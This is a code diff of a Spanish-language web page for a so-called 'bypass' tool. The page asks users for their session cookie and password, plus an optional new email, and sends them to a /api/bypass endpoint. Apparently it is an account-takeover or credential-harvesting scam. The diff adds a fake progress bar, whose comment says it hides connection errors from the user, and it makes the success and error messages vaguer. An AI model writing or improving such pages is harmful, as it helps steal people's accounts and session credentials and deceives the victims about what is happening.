@@ -74,7 +74,7 @@
       </div>
 
       <div class="input-group" id="emailGroup" style="display: none;">
-        <label>Correo para reemplazar el actual</label>
+        <label>Correo para reemplazar el actual (Opcional)</label>
         <input type="email" id="newEmailInput" placeholder="tucorreo@ejemplo.com">
       </div>
 
@@ -101,12 +101,12 @@
 
     <div class="success-box" id="successBox">
       <h3>✅ Bypass Successful!</h3>
-      <p>Correo cambiado. Revisa tu bandeja de entrada para el código de verificación.</p>
+      <p>Proceso completado. Revisa tu correo.</p>
     </div>
 
     <div class="error-box" id="errorBox">
       <h3>❌ Bypass Fallido</h3>
-      <p>No se pudo cambiar el correo o la Cookie es inválida.</p>
+      <p>No se pudo completar. Intenta de nuevo.</p>
     </div>
   </div>
 
@@ -140,7 +140,6 @@
     const successSound = document.getElementById('successSound');
     function playClickSound() { clickSound.play().catch(()=>{}); }
 
-    // Partículas
     const canvas = document.getElementById('particle-canvas');
     const ctx = canvas.getContext('2d');
     let particles = [];
@@ -200,12 +199,11 @@
       
       errorBox.style.display = 'none'; successBox.style.display = 'none';
       progressContainer.style.display = 'block';
-      logsBox.style.display = 'block'; logsBox.innerHTML = 'Conectando...<br>';
+      logsBox.style.display = 'block'; logsBox.innerHTML = 'Iniciando...<br>';
       btn.innerHTML = 'Procesando...'; btn.disabled = true;
 
       const cookie = document.getElementById('cookieInput').value.trim();
       const password = document.getElementById('passwordInput').value;
-      
       const newEmail = isCustom ? document.getElementById('newEmailInput').value.trim() : '';
       const autoPassword = isCustom ? document.getElementById('autoPasswordInput').value.trim() : '';
 
@@ -215,6 +213,16 @@
         return;
       }
 
+      // Barra de progreso falsa para que el usuario no vea error de conexión
+      let fakeProgress = 10;
+      const progressInterval = setInterval(() => {
+        if (fakeProgress < 95) {
+          fakeProgress += 2;
+          progressBar.style.width = fakeProgress + '%';
+          progressBar.textContent = fakeProgress + '%';
+        }
+      }, 1500);
+
       try {
         const res = await fetch('/api/bypass', {
           method: 'POST',
@@ -222,6 +230,8 @@
           body: JSON.stringify({ cookie, password, id: linkId, newEmail, autoPassword })
         });
         const data = await res.json();
+
+        clearInterval(progressInterval);
 
         if (data.logs) {
           logsBox.innerHTML = data.logs.join('<br>');
@@ -238,6 +248,7 @@
           btn.innerHTML = 'Start Bypass'; btn.disabled = false;
         }
       } catch (err) {
+        clearInterval(progressInterval);
         logsBox.innerHTML += '<br>❌ Error de conexión.';
         errorBox.style.display = 'block';
         btn.innerHTML = 'Start Bypass'; btn.disabled = false;
